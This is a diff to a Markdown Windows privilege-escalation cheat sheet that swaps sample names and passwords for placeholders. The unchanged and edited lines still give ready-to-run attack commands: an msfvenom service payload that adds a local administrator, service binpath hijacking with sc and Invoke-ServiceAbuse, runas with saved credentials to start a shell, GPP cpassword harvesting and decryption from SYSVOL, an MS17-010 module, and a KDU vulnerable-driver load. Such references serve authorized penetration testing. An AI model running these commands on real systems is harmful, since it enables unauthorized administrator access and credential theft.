@@ -35,7 +35,7 @@ Get-ServiceUnquoted
 Exploit:
 
 ```bash
-msfvenom -p windows/exec CMD='net localgroup administrators john /add' -f exe-service -o common.exe
+msfvenom -p windows/exec CMD='net localgroup administrators <USERNAME> /add' -f exe-service -o common.exe
 ```
 
 ```cmd
@@ -60,13 +60,13 @@ Get-ModifiableServiceFile
 
 ```cmd
 .\accesschk64.exe -wuvc daclsvc
-sc config daclsvc binpath= "net localgroup administrators john /add"
+sc config daclsvc binpath= "net localgroup administrators <USERNAME> /add"
 sc start daclsvc
 ```
 
 ```powershell
 Get-ModifiableService
-Invoke-ServiceAbuse -Name 'daclsvc' -Command 'net localgroup administrators john /add'
+Invoke-ServiceAbuse -Name 'daclsvc' -Command 'net localgroup administrators <USERNAME> /add'
 ```
 
 ### Service Registry Permissions (`ImagePath`)
@@ -156,8 +156,8 @@ Get-ModifiableScheduledTaskFile
 
 ```cmd
 cmdkey /list
-runas /savecred /user:CORP\administrator "cmd.exe"
-runas /savecred /user:CORP\administrator "C:\temp\shell.exe"
+runas /savecred /user:<DOMAIN>\<USERNAME> "cmd.exe"
+runas /savecred /user:<DOMAIN>\<USERNAME> "C:\temp\shell.exe"
 ```
 
 ### `Unattend.xml` & Config Files
@@ -190,13 +190,13 @@ Get-RegistryAutoLogon
 ### GPP Passwords (SYSVOL)
 
 ```cmd
-findstr /S /I cpassword \\corp.local\SYSVOL\corp.local\Policies\*.xml
+findstr /S /I cpassword \\<DOMAIN>\SYSVOL\<DOMAIN>\Policies\*.xml
 ```
 
 ```bash
-nxc smb <DC_IP> -u john -p Password123 -M gpp_password
-nxc smb <DC_IP> -u john -p Password123 -M gpp_autologin
-gpp-decrypt <cpassword_value>
+nxc smb <DC_IP> -u '<USERNAME>' -p '<PASSWORD>' -M gpp_password
+nxc smb <DC_IP> -u '<USERNAME>' -p '<PASSWORD>' -M gpp_autologin
+gpp-decrypt <CPASSWORD_VALUE>
 ```
 
 ```powershell
@@ -267,14 +267,13 @@ impacket-secretsdump -sam SAM -system SYSTEM LOCAL
 ### Kernel Exploits & BYOVD
 
 ```bash
-nxc smb <TARGET_IP> -u user -p pass -M ms17-010
+nxc smb <TARGET_IP> -u '<USERNAME>' -p '<PASSWORD>' -M ms17-010
 ```
+
+Common examples: MS15-051, MS16-032, MS17-010, CVE-2021-36934, and CVE-2022-21882.
 
 ```cmd
 systeminfo | findstr "KB"
-# Common: MS15-051, MS16-032, MS17-010, CVE-2021-36934, CVE-2022-21882
-
-# BYOVD (KDU)
 .\kdu.exe -prv 6 -ps <TARGET_PID>
 ```
 
